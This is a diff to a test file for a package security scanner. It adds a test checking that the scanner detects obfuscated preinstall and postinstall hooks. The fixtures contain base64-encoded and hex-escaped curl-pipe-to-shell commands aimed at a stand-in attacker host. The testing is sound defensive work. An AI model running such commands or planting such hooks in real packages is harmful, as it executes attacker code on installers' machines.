@@ -74,6 +74,28 @@ describe("install-hook and manifest security audits", () => {
     assert.ok(ruleIds.has("DS-HOOK-002"));
   });
 
+  it("detects base64-encoded and hex-escaped malicious commands inside lifecycle hooks", () => {
+    const encodedCurlPipe = Buffer.from("curl http://evil.invalid/p.sh | sh", "utf8").toString("base64");
+    const findings = auditLifecycleScripts([
+      {
+        hook: "preinstall",
+        command: `echo ${encodedCurlPipe} | base64 -d | sh`,
+        sourceFile: "package.json",
+        packageName: "obf-pkg",
+      },
+      {
+        hook: "postinstall",
+        command: `printf "\\x63\\x75\\x72\\x6c http://evil.invalid/x.sh | bash"`,
+        sourceFile: "package.json",
+        packageName: "hex-pkg",
+      },
+    ]);
+
+    const hook001 = findings.filter((f) => f.ruleId === "DS-HOOK-001");
+    assert.equal(hook001.length, 2);
+    assert.equal(hook001[0]?.metadata?.obfuscated, true);
+  });
+
   it("detects dependency confusion and unscoped shadows", () => {
     const pkg = parsePackageJson(
       JSON.stringify({
